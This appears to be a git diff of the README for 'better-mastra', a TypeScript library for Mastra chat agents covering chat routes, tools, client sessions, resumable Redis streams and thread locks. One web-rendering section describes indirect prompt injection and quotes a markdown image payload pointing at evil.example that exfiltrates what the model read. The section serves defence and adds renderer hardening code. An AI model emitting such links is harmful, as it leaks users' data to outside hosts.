@@ -27,7 +27,7 @@ ESM only, Node 20+ or Bun. Every peer is optional and loaded only by the subpath
 | `better-mastra/resumable` | Turns that keep running past a disconnect, reconnectable across replicas; a thread lock | a Redis client, or none |
 | `better-mastra/tools` | `defineTool`: a tool plus its tier, card and hidden inputs; deferred tools; dry runs | `@mastra/core`, `zod` |
 | `better-mastra/client` | Framework-free chat session: turns, approvals, client actions, resume, tool cards, attachment drafts | `ai`, `zod` |
-| `better-mastra/react`, `better-mastra/vue` | Hooks/composables and `ToolParts` over a chat session | `ai`, `zod`, `react` or `vue` |
+| `better-mastra/react`, `better-mastra/vue` | Hooks and composables over a chat session | `ai`, `zod`, `react` or `vue` |
 | `better-mastra/react/markdown` | Streaming markdown for React Native, word by word with fade-in | `react-native`, `react-native-markdown-display` |
 | `better-mastra/dictation` (`/react`, `/vue`, `/server`) | Live speech to text with Soniox | `react` or `vue` for the bindings |
 | `better-mastra/embeddings` | Cached query embeddings and batched document embeddings | `ai` |
@@ -52,7 +52,8 @@ import { createMemory } from 'better-mastra'
 import { createChatRoute } from 'better-mastra/hono'
 import { createLlmRegistry } from 'better-mastra/models'
 import { pgStorage } from 'better-mastra/pg'
-import { chatTurnBodySchema, createChatAgent, runChatTurn } from 'better-mastra/turn'
+import { chatTurnBodySchema } from 'better-mastra/protocol'
+import { createChatAgent, runChatTurn } from 'better-mastra/turn'
 import { RequestContext } from '@mastra/core/request-context'
 
 const llms = await createLlmRegistry({ keys: { openrouter: process.env.OPENROUTER_API_KEY } })
@@ -69,7 +70,7 @@ const app = new Hono()
 app.route('/', createChatRoute({
 	path: '/chat',
 	auth: (c) => getUser(c), // null answers 401
-	parseBody: (json) => chatTurnBodySchema.safeParse(json).data, // undefined answers 400
+	bodySchema: chatTurnBodySchema, // a body that fails it answers 400
 	runTurn: (request) =>
 		runChatTurn(request, {
 			mastra,
@@ -88,7 +89,7 @@ app.route('/', createChatRoute({
 }))
 ```
 
-`chatTurnBodySchema` (also in the browser-safe `better-mastra/protocol`) parses the body the chat session sends. It is a plain zod object, so zod's own `omit` and `extend` make it yours, and `parseChatTurnBody(schema, json)` parses with it and then checks every message part with the AI SDK:
+`chatTurnBodySchema` (from the browser-safe `better-mastra/protocol`) parses the body the chat session sends. It is a plain zod object, so zod's own `omit` and `extend` make it yours. `createChatRoute` parses with your `bodySchema` and then checks every message part with the AI SDK:
 
 ```ts
 const bodySchema = chatTurnBodySchema
@@ -98,11 +99,9 @@ const bodySchema = chatTurnBodySchema
 		resume: chatResumeSchema.extend({ data: myResumeData }).optional(),
 		locale: z.enum(['da', 'en'])
 	})
-
-parseBody: (json) => parseChatTurnBody(bodySchema, json) // undefined answers 400
 ```
 
-`createChatRoute({ bodySchema })` is the same as that `parseBody`. Put the app's own checks on the schema with zod's `refine`, async ones too. A body that fails one answers 400:
+Put the app's own checks on the schema with zod's `refine`, async ones too. A body that fails one answers 400:
 
 ```ts
 const bodySchema = chatTurnBodySchema.refine((body) =>
@@ -112,7 +111,7 @@ const bodySchema = chatTurnBodySchema.refine((body) =>
 ) // only PNG screenshots may be attached
 ```
 
-The check runs before the AI SDK checks the parts, so read a part's fields as untrusted. A check that needs the caller belongs in `parseBody`.
+The check runs before the AI SDK checks the parts, so read a part's fields as untrusted. A check that needs the caller belongs in `runChatTurn`'s `gate`.
 
 `defineChatErrors` gives an app its own refusal codes beside the built-in ones:
 
@@ -151,7 +150,7 @@ function Chat() {
 }
 ```
 
-The session lives outside the framework, so every screen showing the thread shows the same running answer. `createChatSessions` keeps one per thread and stops the ones off screen.
+The session lives outside the framework, so every screen showing the thread shows the same running answer. `createChatSessions` keeps one per thread, at most 50, and stops the ones off screen.
 
 ## Models (`better-mastra/models`)
 
@@ -173,21 +172,21 @@ await llms.cost({ modelId, steps, usage }) // reported by the route, or estimate
 
 `usage` takes a turn's `readStreamTextUsage(event.totalUsage)` as it is, cache reads (`cacheReadTokens`) and writes included, so `llms.cost({ modelId, steps: event.steps, usage: readStreamTextUsage(event.totalUsage) })` needs no remapping.
 
-A route without a key is not loaded, nor is its SDK, so missing optional peers never break startup. Built-in routes: `openrouter`, `anthropic-direct`, `openai-direct`, `requesty`, `inception`, `vertex-eu`; add or replace routes with `routes`. Keep the full id in config and metrics; only the SDK sees the provider's id. `parseModelId(id, { routes })` reads an id the same way without loading the registry or its keys.
+A route without a key is not loaded, nor is its SDK, so missing optional peers never break startup. Built-in routes: `openrouter`, `anthropic-direct`, `openai-direct`, `requesty`, `inception`, `vertex-eu`; add or replace routes with `routes`. Keep the full id in config and metrics; only the SDK sees the provider's id.
 
 A model missing from the pricing table costs `null` on a route that does not report its own spend (Vertex, Inception, the direct APIs); pass `pricing` for the models you use.
 
-Also here: `withLlmMode('batch')` to send background work through OpenRouter's Batch API, `anthropicSafeZodSchema`, `estimateModelCostUsd`, and `AiBillingError` for 402s.
+Also here: `withLlmMode('batch')` to send background work through OpenRouter's Batch API.
 
 ## Chat turn (`better-mastra/turn`)
 
 - **`createChatAgent`**: a Mastra agent whose instructions, model, tools and options come from the turn plan `prepare` returns, so "what does the model get" has one answer. Turn and first-chunk timeouts, a tool-call budget, retries on provider failure, and `stopAfterTools` to end a run after a question card or a handoff.
 - **`runChatTurn`**: one chat request after authentication (see the quick start).
 - **`defineRequestContext(schema)`**: typed request context values; `defineRequestContextHolder` for values that must never be serialized into a snapshot or span.
-- **`createThreadHandlers`**: list, read and delete the caller's threads, and rate answers. Its `ownsThread(scope, threadId)` is the check `createChatRoute` needs with `resumable`, from the `resourceId(scope)` it already has; pass the handlers `resumable` so a first turn still running counts too. With `belongsTo`, that running first turn answers `undefined` until its thread is stored, since the stream knows only the resource and not which member started it. Without the handlers, `ownsThread({ memory, threadId, resourceId, resumable })` answers the same. Their inputs and outputs on the wire are zod schemas in `better-mastra/protocol`: `listThreadsInputSchema`, `getThreadInputSchema`, `deleteThreadInputSchema`, `threadSummarySchema` (ISO dates, no title as null) and `pendingChangeSchema`. Narrow the thread id to yours with `.extend({ threadId: z.uuid() })`.
+- **`createThreadHandlers`**: list, read and delete the caller's threads, and rate answers. Ratings live in the `ratings` store you pass (an `AnswerRatingStore`); without one, `get` shows none and `rate` throws. Its `ownsThread(scope, threadId)` is the check `createChatRoute` needs with `resumable`, from the `resourceId(scope)` it already has; pass the handlers `resumable` so a first turn still running counts too. Their inputs and outputs on the wire are zod schemas in `better-mastra/protocol`: `listThreadsInputSchema`, `getThreadInputSchema`, `deleteThreadInputSchema`, `threadSummarySchema` (ISO dates, no title as null) and `pendingChangeSchema`. Narrow the thread id to yours with `.extend({ threadId: z.uuid() })`.
 - **`sweepOldThreads`** and **`sweepAbandonedRuns`**: nothing runs them for you. Without a scheduled job of yours, old threads (with the customer text they quote) and suspended approvals stay in the `mastra` schema for good. `sweepAbandonedRuns` takes the `workflows` store or the `memory` it is read from, and `lock: threadLock` to leave a run a turn is resuming.
 - **`deleteResourceThreads({ memory, resourceId, agent })`**: deletes all of a user's threads when the account goes, each with `deleteThreadEverywhere`. A plain `memory.deleteThread` leaves the suspended runs behind, and they quote the conversation. Returns how many it deleted; with `onError` one failing thread does not stop the rest. The thread row goes last, so a thread whose delete failed partway is still listed, and running it again finishes it.
-- **`createReplySuggestionsAgent`**: short replies offered after an answer. They stream after the answer's `finish`, so the answer never waits for them: the chat session ends its turn when the answer is complete and takes the replies as they arrive. `replySuggestions: { holdFinish: true }` keeps the `finish` until they are in, for a client that stops reading there. Pass `providerOptions` (as `resolveLlm()` returns them) to set the reasoning effort: a model left at its provider's default can think for longer than the replies are worth.
+- **`createReplySuggestionsAgent`**: short replies offered after an answer. They stream after the answer's `finish`, so the answer never waits for them: the chat session ends its turn when the answer is complete and takes the replies as they arrive; the server gives up on them 6 s after `finish`. Set the reasoning effort on the model its `model()` returns: a model left at its provider's default can think for longer than the replies are worth.
 - **`defineModelArms`**: model experiments by thread: a thread keeps its arm for life.
 
 The plan splits instructions three ways so the provider's cache keeps hitting: `instructions` (stable, cached), `perRequestInstructions` (per thread), and `signal` (per request, sent after the user's message and never stored).
@@ -254,40 +253,11 @@ plan: { tools: toolset, clientTools: page.clientTools, toolTiers: { ...toolTiers
 page.approvalTools // the actions the panel asks to confirm; page.names lists them all
 ```
 
-`better-mastra-tool-manifest src/tools.ts src/generated/tool-manifest.ts` writes the client's manifest from the same definitions; `--name` names the export, `--type Manifest:./types` annotates it with your type, and `--check` (for CI) fails when the file is out of date. On the client, `createToolRefresh(toolManifest, { tasks: refetchTasks })` is an `onToolResult` that refetches what each tool `invalidates`, typed so a namespace without a refetch fails the typecheck.
+`better-mastra-tool-manifest src/tools.ts src/generated/tool-manifest.ts` writes the client's manifest from the same definitions, read from the module's `tools` export (an array of `defineTool` results; a third argument names another export). To load stubs first, run it under `bun --preload <file>`. `--name` names the generated export, `--type Manifest:./types` annotates it with your type, and `--check` (for CI) fails when the file is out of date. On the client, `createToolRefresh(toolManifest, { tasks: refetchTasks })` is an `onToolResult` that refetches what each tool `invalidates`, typed so a namespace without a refetch fails the typecheck.
 
-`toolInputSchema(zodSchema)` describes a zod input for the model: dates as ISO strings, and without the regular expression zod writes for every string format (190 characters for a UUID, 330 for a datetime, on every request). A standard format loses its `pattern` and its `format`, except a date or time format, which is how the model knows what to write; a pattern you wrote with `.regex()` stays. The server validates with the zod schema either way. `{ stringChecks: 'full' }` sends zod's JSON Schema as it is.
+`toolInputSchema(zodSchema)` describes a zod input for the model: dates as ISO strings, and without the regular expression zod writes for every string format (190 characters for a UUID, 330 for a datetime, on every request). A standard format loses its `pattern` and its `format`, except a date or time format, which is how the model knows what to write; a pattern you wrote with `.regex()` stays. The server validates with the zod schema either way.
 
-A tool without `execute` is a client tool. `meta` keeps your server's own data on a definition (a gate, a permission) without it reaching the manifest. `deferredTool` and `deferredToolSearch` keep a large tool catalog out of the prompt without breaking Anthropic's prompt cache; `markDryRun` turns every write into a marker for evals. `jsonSchemaInput(schema)` takes a JSON Schema, such as an MCP tool's, as a tool input.
-
-A write tool can carry its `change`: the confirm card's fields (they reach the manifest), a `guard` whose sentence the model reads when the change must not run, the read before the write, and the result with its undo record, which is what the tool returns. Once the write has happened, a failure reaches the model as "could not be read back", never as "nothing changed":
-
-```ts
-defineTool({
-	tool: { id: 'budget_set', description, inputSchema, execute: ({ budgetId, amount }) => budgets.set(budgetId, amount) },
-	tier: 'approval',
-	change: {
-		confirmFields: [{ path: 'amount', format: { kind: 'amount' } }],
-		guard: async ({ input }) => ((await budgets.isClosed(input.budgetId)) ? 'That month is closed.' : undefined),
-		readBefore: ({ input }) => budgets.get(input.budgetId),
-		toResult: ({ input, before }) => ({
-			budgetId: input.budgetId,
-			undo: { kind: 'budgetAmount', budgetId: input.budgetId, previous: before.amount, next: input.amount }
-		})
-	}
-})
-```
-
-Undo then writes the previous value back only while the target still holds the value the change wrote, so a later edit by the user is never overwritten. `undoTarget` is that rule for one target and `tallyUndo` counts the outcomes:
-
-```ts
-const outcome = await undoTarget({
-	read: async () => (await budgets.get(record.budgetId))?.amount,
-	previous: record.previous,
-	next: record.next,
-	write: (amount) => budgets.set(record.budgetId, amount)
-}) // 'undone' | 'alreadyUndone' | 'changedSince' | 'failed'
-```
+A tool without `execute` is a client tool. `deferredTool` and `deferredToolSearch` keep a large tool catalog out of the prompt without breaking Anthropic's prompt cache; `markDryRun` turns every write into a marker for evals. `jsonSchemaInput(schema)` takes a JSON Schema, such as an MCP tool's, as a tool input.
 
 Whatever `execute` throws is what the model, the stored thread and the client read. With `maskErrors: true` (or `{ sentence, onError }`), only a `ToolRefusal`'s message and an abort get through; any other error goes to `onError` and the model reads one fixed sentence:
 
@@ -309,11 +279,11 @@ defineTool({
 
 - **Client actions**: `defineClientAction({ name, description, inputSchema, handler })` gives the model a tool that runs on the device (navigate, open a sheet). Pass them as `clientActions`, read per request, so the screen on top decides.
 - **Screen context**: `createScreenContextStack` plus `useScreenContext(stack, { read, actions })` tells the chat what the user is looking at.
-- **Tool cards**: `createCardRegistry({ schemas, toolCard })` resolves tool parts to typed cards; `<ToolParts parts registry cards Steps />` draws them, folding runs of steps into an activity list.
-- **Streaming text**: `useWordReveal(text, streaming)` reveals whole words every 40 ms. In React Native, `<StreamingMarkdown text streaming />` from `better-mastra/react/markdown` renders it, re-parsing only the last paragraph. It takes your own `rules` (a code block, a table) and `markdownit` parser, so one component draws the streaming and the finished answer; keep both objects' identity stable.
+- **Tool cards**: `createCardRegistry({ schemas, toolCard })` resolves tool parts to typed cards, and `registry.fold(parts, { ...view, messageId, last })` folds runs of steps into groups for an activity list; draw the items yourself.
+- **Streaming text**: `useWordReveal(text, streaming)` in React reveals whole words every 40 ms. In React Native, `<StreamingMarkdown text streaming />` from `better-mastra/react/markdown` renders it, re-parsing only the last paragraph. It takes your own `rules` (a code block, a table), so one component draws the streaming and the finished answer; keep its identity stable.
 - **Resume**: with `resume: true` and `resumeOn: [resumeOnVisible, resumeOnOnline]` (or `resumeOnAppActive(AppState)` and `resumeOnNetworkRegain(NetInfo)` in React Native) the session reattaches to a running answer.
 
-- **Events**: `onToolResult` per tool result, `onSaved` when a request ended with its answer stored (never for a stop, a failure or a reattach that found nothing), `onFailure` for analytics. A turn that ends `failed` says why in `failure.kind`: `refused`, `server-error`, `connection-lost`, `follow-up-budget-exhausted`, or `truncated` when the model reached its output-token limit, where Try again writes the answer again. `pendingApproval(turn)` is the approval a waiting turn waits for. `prepareBody(request, body)` gets the default body to add your fields to. A refusal carries `retryAfterSeconds` when the server sent one.
+- **Events**: `onToolResult` per tool result, `onSaved` when a request ended with its answer stored (never for a stop, a failure or a reattach that found nothing), `onFailure` for analytics. A turn that ends `failed` says why in `failure.kind`: `refused`, `server-error`, `connection-lost`, `follow-up-budget-exhausted`, or `truncated` when the model reached its output-token limit, where Try again writes the answer again. `view.pendingApproval` (below) is the approval a waiting turn waits for. `prepareBody(request, body)` gets the default body to add your fields to. A refusal carries `retryAfterSeconds` when the server sent one.
 
 ### What a chat panel draws
 
@@ -337,22 +307,21 @@ The session's state is low-level; the helpers below read it the way a chat panel
   	})
   ```
 - **Composer**: `useChatComposer(thread, { files, uploading, queue })` (Vue and React) returns `text` (with `setText` in React), `canSend` and `submit()`. A message the turn hands back (`restoredDraft`) returns to the field once, and only into an empty one. Text queues while the turn runs; a message with files never does, and nothing goes out while `uploading()` is true. With `queue: false`, no text queues either: `canSend` is false and `submit()` returns false until the turn ends, and the text stays in the field. `submit()` clears the text when the message went out; reset the attachments when it returns true. The composer hands the text over as typed, and the turn trims it before it sends or queues it, so leading and trailing whitespace never reach the server.
-- **Tool status**: `toolPartStatus(part, { ...view, messageId: message.id })` reads a tool part as `running`, `waiting`, `done`, `failed` or `declined`. A call still without a result once the turn is no longer busy never ran, so it is `failed` instead of a spinner that turns for ever; while the turn `waiting`s for the user it is `waiting`. `busy` and `waiting` are about the newest answer (`latestAssistantId`), not the whole thread. With `messageId`, a call cut off in an older answer is `failed` while a new answer streams; without it, that call reads `running`. A change the session marked (`changeMarks`, on the view) reads `failed` once the server no longer has it, and `declined` when the user moved on, instead of `waiting` for ever. `registry.fold(parts, { ...view, messageId: message.id, last })` gives each `steps` group `working` (a step runs, or the group ends the message while busy) and a `failed` count, read the way `toolPartStatus` reads each step. Without a card registry, `foldToolParts(parts, { isStep, ...view, messageId: message.id, last })` folds the parts themselves by your own `isStep(part)`, with the same keys, `working` and `failed`; leave out the parts that draw nothing first. `<ToolParts busy waiting changeMarks messageId latestAssistantId last>` passes the same options to `fold` and its `working` and `failed` to `Steps`, so its count matches each card's `toolPartStatus`.
+- **Tool status**: `toolPartStatus(part, { ...view, messageId: message.id })` reads a tool part as `running`, `waiting`, `done`, `failed` or `declined`. A call still without a result once the turn is no longer busy never ran, so it is `failed` instead of a spinner that turns for ever; while the turn `waiting`s for the user it is `waiting`. `busy` and `waiting` are about the newest answer (`latestAssistantId`), not the whole thread. With `messageId`, a call cut off in an older answer is `failed` while a new answer streams; without it, that call reads `running`. A change the session marked (`changeMarks`, on the view) reads `failed` once the server no longer has it, and `declined` when the user moved on, instead of `waiting` for ever. `registry.fold(parts, { ...view, messageId: message.id, last })` gives each `steps` group `working` (a step runs, or the group ends the message while busy) and a `failed` count, read the way `toolPartStatus` reads each step. Without a card registry, `foldToolParts(parts, { isStep, ...view, messageId: message.id, last })` folds the parts themselves by your own `isStep(part)`, with the same keys, `working` and `failed`; leave out the parts that draw nothing first.
 - **Labels**: `describeToolInput(input, { limit: 6, maxLength: 80, omit: [] })` gives one `{ key, value }` line per field with a value, for an approval prompt. `limit: Infinity` gives a line for every field, and `maxLength: Infinity` never clips a value. `humanizeToolName(name)` reads `navigateToPage` as "Navigate to page"; with `{ namespaceSeparator: '_', withoutNamespace }` it reads `deal_getKanbanStats` as "Get kanban stats".
 
 Nothing in `/client` or `/react` touches the DOM, so both run in React Native.
 
 ### Rendering an answer on the web
 
-The answer is untrusted text: the model writes it from whatever its tools read, and a document can tell it what to write. A markdown renderer built for your own content will happily load `![](https://evil.example/?d=…)` as the answer streams, sending what the model read to another host with no click. Render answers with raw HTML off, no images or other remote loads, and links limited to `isSafeUrl` from `better-mastra/client` (the React Native `StreamingMarkdown` already does this). With markdown-it:
+The answer is untrusted text: the model writes it from whatever its tools read, and a document can tell it what to write. A markdown renderer built for your own content will happily load `![](https://evil.example/?d=…)` as the answer streams, sending what the model read to another host with no click. Render answers with raw HTML off, no images or other remote loads, and links limited to web, mail, phone and relative ones (the React Native `StreamingMarkdown` already does this). With markdown-it:
 
 ```ts
 import MarkdownIt from 'markdown-it'
-import { isSafeUrl } from 'better-mastra/client'
 
 const answerMarkdown = new MarkdownIt({ html: false, linkify: true })
 answerMarkdown.disable(['image'])
-answerMarkdown.validateLink = (url) => isSafeUrl(url)
+answerMarkdown.validateLink = (url) => /^(?:(?:https?|mailto|tel):|[#/]|\.{1,2}\/)/i.test(url.trim())
 // Open links in a new tab without the opener.
 answerMarkdown.renderer.rules.link_open = (tokens, i, options, _env, self) => {
 	tokens[i]?.attrSet('target', '_blank')
@@ -392,7 +361,7 @@ createChatAgent({ id: 'chat', memory, processors: [chatAttachments.processor] })
 
 runChatTurn(request, {
 	prepare: async ({ scope, messages, threadKey }) => ({
-		requestContext: chatContext.create({ userId: scope.userId }, threadKey),
+		requestContext: chatContext.create({ userId: scope.userId }),
 		plan: planFor(scope),
 		messages: await chatAttachments.resolveMessages(messages, { userId: scope.userId, threadId: threadKey.threadId })
 	})
@@ -428,7 +397,7 @@ Storage and memory presets are synchronous; pools connect on their first query, 
 
 ```ts
 import { Mastra } from '@mastra/core'
-import { createMemory, shutdown } from 'better-mastra' // presets come from the package root
+import { createMemory, shutdown } from 'better-mastra'
 import { openRouterRoute } from 'better-mastra/openrouter'
 import { pgStorage } from 'better-mastra/pg' // or libsqlStorage from 'better-mastra/libsql'
 
@@ -445,27 +414,26 @@ await shutdown({ mastra, memory, storage })
 
 `pgStorage` keeps Mastra in its own schema (`mastra`, plus `mastra_observability`), turns keep-alive on and logs a severed idle connection instead of crashing. `storage.postgres` is the same store typed as `@mastra/pg`'s `PostgresStoreVNext` (`PostgresStore` with `observabilitySchema: false`), for code that names that type. `createMemory` keeps message history in thread scope; pass `observer` to turn on observational memory. `observationMessageTokens` (15,000) is when observations replace raw messages, and `reflectionObservationTokens` (Mastra's 40,000) is when the Reflector condenses the observations: lower it to keep a long-running thread's prompt small. `checkHealth({ checks })` pings stores and checks provider keys without spending tokens.
 
-`pgStorage` and `libsqlStorage` from the package root are the same presets loaded on call (they return promises); they stay for compatibility.
-
 ## Resumable streams (`better-mastra/resumable`)
 
 Opt-in. A dropped connection no longer aborts the turn: the client reconnects with AI SDK `reconnectToStream` (`useChat({ resume: true })`) and gets a full replay of the current assistant message plus the live tail (`resumeStreamIsReplay: true`, the `DefaultChatTransport` default).
 
-With the chat route, pass the registry and an ownership check; the route then adds `GET {path}/:threadId/stream` and `POST {path}/:threadId/stop`, which the chat client in `better-mastra/client` already calls:
+`createChatCoordinator` gives the streams and the thread lock on one Redis key per thread. With the chat route, pass the streams and an ownership check; the route then adds `GET {path}/:threadId/stream` and `POST {path}/:threadId/stop`, which the chat client in `better-mastra/client` already calls:
 
 ```ts
 import { RedisClient } from 'bun'
 import { createChatRoute } from 'better-mastra/hono'
-import { bunRedis, createResumableStreams } from 'better-mastra/resumable'
+import { bunRedis, createChatCoordinator } from 'better-mastra/resumable'
 
-// A command client with command timeouts cannot duplicate itself: pass `connect` for the blocking connections.
-const resumable = createResumableStreams({
-	redis: bunRedis(commands, { connect: () => new RedisClient(process.env.REDIS_URL) })
+// A command client with command timeouts cannot duplicate itself: pass `connect` for the subscriber connection.
+const { lock, resumable } = createChatCoordinator({
+	redis: bunRedis(commands, { connect: async () => new RedisClient(process.env.REDIS_URL) })
 })
 
 app.route('/', createChatRoute({
-	path: '/chat', auth, bodySchema, runTurn, resumable,
-	ownsThread: (threadId, auth) => threads.ownsThread(scopeOf(auth), threadId) // createThreadHandlers({ resumable, … })
+	path: '/chat', auth, bodySchema, resumable,
+	runTurn: (request) => runChatTurn(request, { lock /* … */ }),
+	ownsThread: (threadId, auth) => threads.ownsThread(scopeOf(auth), threadId) // createThreadHandlers({ lock, resumable, … })
 }))
 
 // shutdown: new turns get 503 { status: 'draining' }, which the client retries; active ones get drainTimeoutMs (90 s)
@@ -474,7 +442,7 @@ await resumable.close()
 
 `close()` waits up to `drainTimeoutMs` (90 s, past the agent's 80 s turn timeout) for running turns, then aborts the rest; keep your platform's shutdown grace longer than that. A turn the registry aborts carries the reason (`stop`, `superseded`, `shutdown`) on its signal, and only `stop` counts as the user stopping.
 
-Leave `redis` out for one process (local development, a single instance): turns are then resumable and stoppable on that process only.
+Leave `redis` out for one process (local development, a single instance): turns are then resumable and stoppable on that process only, and `createResumableStreams({})` alone does the same.
 
 Without the route, wire it yourself:
 
@@ -491,31 +459,30 @@ if (!resumed) return new Response(null, { status: 204 })
 await resumable.stop(threadId)
 ```
 
-A turn that goes on with an earlier answer (an approved change, a resumed run, a client action's result) streams only what it adds, so its replay alone could open on the result of a tool call it never started. Pass `replayPrefix: replayPrefixOf(body.messages)` to `start()` and a reconnecting reader gets the earlier answer after the turn's `start`, which makes the replay the whole answer; the chat route does this for you.
+A turn that goes on with an earlier answer (an approved change, a resumed run, a client action's result) streams only what it adds, so its replay alone could open on the result of a tool call it never started. Pass the chunks that rebuild the earlier answer as `replayPrefix` to `start()` and a reconnecting reader gets them after the turn's `start`, which makes the replay the whole answer; the chat route does this for you.
 
-A new `start()` on a thread whose turn still runs aborts that turn, on this replica or another. A stopped turn gets `stopTimeoutMs` (5 s) to end its stream; after that it ends with an `abort` chunk, so a tool that ignores its abort signal cannot keep the turn open.
+A new `start()` on a thread whose turn still runs aborts that turn, on this replica or another. A stopped turn gets 5 s to end its stream; after that it ends with an `abort` chunk, so a tool that ignores its abort signal cannot keep the turn open.
 
-The adapters need Redis 6.2 or newer (`SET … GET`). Use `ioRedis(client)` for ioredis. Both adapters open extra connections with `duplicate()`: one subscriber per replica, and one per cross-replica reader (for `XREAD BLOCK`). When the command client cannot duplicate itself (one wrapped to time its commands out), pass the connections separately: `bunRedis(commands, { connect: () => newSubscriberConnection() })`. Sticky sessions keep reconnects on the owner, where they cost nothing.
+The thread lock and the locator run as `EVAL` scripts, and the streams use `XADD` and `XREAD`. `bunRedis` opens one subscriber connection per replica with `duplicate()`; a cross-replica reader gets the owner's chunks over that subscriber and catches up with a non-blocking `XREAD` on the command client. When the command client cannot duplicate itself (one wrapped to time its commands out), pass the connection separately: `bunRedis(commands, { connect: async () => newSubscriberConnection() })`. Sticky sessions keep reconnects on the owner, where they cost nothing.
 
-Use `upstashRedis(client)` for `@upstash/redis`. Upstash has no blocking `XREAD`, so a cross-replica reader polls every `pollMs` (200 ms); pass `() => Redis.fromEnv()` to create the client on first use.
+Use `upstashRedis(client)` for `@upstash/redis`. Upstash has no blocking `XREAD`, so a cross-replica reader polls every 200 ms; pass `() => Redis.fromEnv()` to create the client on first use.
 
 ### Thread lock
 
-`createThreadLock` is the `lock` port of `runChatTurn` and `createThreadHandlers`: one turn per thread across replicas, on the same Redis adapter. A second request on the thread is refused with `turn_in_progress`, and a thread is never deleted under a running turn.
+The lock is the `lock` port of `runChatTurn` and `createThreadHandlers`: one turn per thread across replicas. A second request on the thread is refused with `turn_in_progress`, and a thread is never deleted under a running turn. Without resumable streams, `createThreadLock` gives the lock alone:
 
 ```ts
-import { createThreadLock } from 'better-mastra/resumable'
+import { bunRedis, createThreadLock } from 'better-mastra/resumable'
 
-const lock = createThreadLock({ redis: bunRedis(redis) }) // or ioRedis, upstashRedis
+const lock = createThreadLock({ redis: bunRedis(redis) }) // or upstashRedis
 
 runChatTurn(request, { lock /* … */ })
 createThreadHandlers({ lock /* … */ })
 ```
 
-A claim is a key only its holder can release (`SET NX PX`, then an owner-checked script), renewed every third of `ttlMs` (30 s) while the turn runs, so a process that dies holds its thread for at most `ttlMs`. Without `redis` it locks within the one process. When Redis does not answer, the turn runs under the process's own lock and the outage is logged: a lock never takes the chat down.
+A claim is a key only its holder can release, renewed every 10 s while the turn runs, so a process that dies holds its thread for at most 30 s. Without `redis` it locks within the one process. When Redis does not answer, the turn runs under the process's own lock and the outage is logged: a lock never takes the chat down.
 
-
-An app that already holds a per-thread lock can keep the locator in the lock's value with `locator: { read, write, expire }`. The locator then lives exactly as long as the lock. `expire` renews it while the turn runs and shortens it to `graceMs` after; leave it out when the lock renews itself. `write` may resolve with the locator it replaced, so a turn still running on another replica is aborted:
+An app that already holds a per-thread lock can use `createResumableStreams` and keep the locator in the lock's value with `locator: { read, write, expire }`, which is required with `redis`. The locator then lives exactly as long as the lock. `expire` renews it while the turn runs and shortens it to the 30 s grace after; leave it out when the lock renews itself. `write` may resolve with the locator it replaced, so a turn still running on another replica is aborted:
 
 ```ts
 createResumableStreams({
@@ -531,7 +498,7 @@ createResumableStreams({
 <details>
 <summary>How it works, Redis cost and failure behaviour</summary>
 
-Chunks are buffered in memory (consecutive text, reasoning and tool-input deltas merged) and fanned out to subscribers. A per-thread locator `{ streamId, owner }` in Redis says which replica owns the turn; the owner writes it once it listens on its control channel. Reconnecting to the owner is served from memory. Reconnecting to another replica publishes a spill request on the owner's control channel; on the first request the owner writes its buffer in one `XADD` to the turn's spill stream, then mirrors new chunks in 50 ms batches (first one immediate), one `XADD` at a time so entries stay ordered on HTTP clients too, until a terminal marker. Every reader of the turn, including one that reconnects again, follows that same stream with `XREAD` from the start.
+Chunks are buffered in memory (consecutive text, reasoning and tool-input deltas merged) and fanned out to subscribers. A per-thread locator `{ streamId, owner }` says which replica owns the turn; it lives where `locator` puts it, which for `createChatCoordinator` is the thread lock's value. The owner writes it once it listens on its control channel. Reconnecting to the owner is served from memory. Reconnecting to another replica publishes a spill request on the owner's control channel; on the first request the owner writes its buffer in one `XADD` to the turn's spill stream, then mirrors new chunks in 50 ms batches (first one immediate), one `XADD` at a time so entries stay ordered on HTTP clients too, until a terminal marker. Every reader of the turn, including one that reconnects again, follows that same stream from the start.
 
 Redis ops for a ~1,500-chunk turn:
 
@@ -539,11 +506,11 @@ Redis ops for a ~1,500-chunk turn:
 |---|---|
 | Mastra durable agents (`CachingPubSub`: cache write + publish per chunk) | ~3,000–4,500 |
 | Coalesced SETEX + PUBLISH | ~600 |
-| This, no reconnect | 2 (locator SET … GET, final PEXPIRE) + 1 PEXPIRE per 10 s of turn, +1 PUBLISH when the thread's last turn ran on another replica |
+| This, no reconnect | 2 (locator write, final PEXPIRE) + 1 PEXPIRE per 10 s of turn, +1 PUBLISH when the thread's last turn ran on another replica |
 | This, same-replica reconnect | +0 for a running turn, +1 GET for a finished one |
 | This, cross-replica reconnect | +1 GET and PUBLISH per reconnect; once per turn +1 XADD per 50 ms batch, 2 EXPIREs and 1 EXPIRE per 30 s; reader XREADs |
 
-Failure behaviour: a buffer over `maxBufferBytes` (2 MB) keeps streaming but new reconnects get 204. If the owner crashes, a cross-replica reconnect gets 204 within 2 s, and a reader already following ends with an `error` chunk after `idleTimeoutMs`; the client reloads the thread from Mastra memory. A reader whose own Redis read fails ends with an `error` chunk too; a failed liveness check is taken as a blip and the reader keeps waiting. If Redis is down, turns still run and same-replica reconnects work; cross-replica reconnects return 204. Finished turns stay resumable for `graceMs` (30 s).
+Failure behaviour: a buffer over 2 MB keeps streaming but new reconnects get 204. If the owner crashes, a cross-replica reconnect gets 204 within 2 s, and a reader already following ends with an `error` chunk after 10 s without data; the client reloads the thread from Mastra memory. A reader whose own Redis read fails ends with an `error` chunk too; a failed liveness check is taken as a blip and the reader keeps waiting. If Redis is down, turns still run and same-replica reconnects work; cross-replica reconnects return 204. Finished turns stay resumable for 30 s.
 
 </details>
 
@@ -575,7 +542,7 @@ const admission = await admitUserRequest({
 // { kind: 'admitted' } | { kind: 'limited', retryAfterSeconds } | { kind: 'unavailable', error }
 ```
 
-For another client, pass `runScript: (script, keys, args) => …`, which runs `EVAL`, or an adapter with `eval` (`bunRedis`, `ioRedis`, `upstashRedis`).
+For another client, pass `runScript: (script, keys, args) => …`, which runs `EVAL`.
 
 `unavailable` means Redis failed or did not answer within `timeoutMs` (3 s), and the choice is yours: let the request through or refuse it. `admissionRefusal` makes it explicit for the turn's `admit`, and a limited request reaches the client with `Retry-After`:
 
@@ -593,10 +560,10 @@ For traces and LLM analytics that hold no conversation text.
 
 `new StripContentProcessor()` is a Mastra span processor that removes the input, the output, the request context, and the attributes that carry instructions, prompts and tool schemas, and keeps ids, timings, usage and cost. Put it in `spanOutputProcessors` of every environment but development.
 
